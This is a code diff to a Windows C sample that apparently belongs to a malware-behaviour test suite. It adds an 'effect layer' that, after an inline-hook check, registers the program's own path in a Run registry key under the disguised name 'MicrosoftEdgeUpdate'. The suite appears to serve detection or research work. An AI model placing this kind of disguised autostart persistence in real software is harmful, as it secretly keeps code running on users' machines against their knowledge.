@@ -14,6 +14,8 @@
 //   x86_64-w64-mingw32-gcc -O2 -o g2_06_inline_hook_detour.exe g2_06_inline_hook_detour.c
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -102,6 +104,20 @@ int main(void) {
     if (g_HookFired != 1) {
         fprintf(stderr, "[-] FAILURE: Inline hook was not triggered.\n");
         return EXIT_FAILURE;
+    }
+
+    // 8. Effect layer: persistence via Run key (C1 v1.1)
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[-] Effect self-path failed.\n");
+        } else if (effect_run_key_persistence(&eff, SAMPLE_ID, "MicrosoftEdgeUpdate",
+                                              selfPath) != 0) {
+            fprintf(stderr, "[-] Effect persistence failed.\n");
+        }
+        effect_flush_receipt(&eff);
     }
 
     printf("[+] Inline hook detour executed successfully. Proof verified.\n");
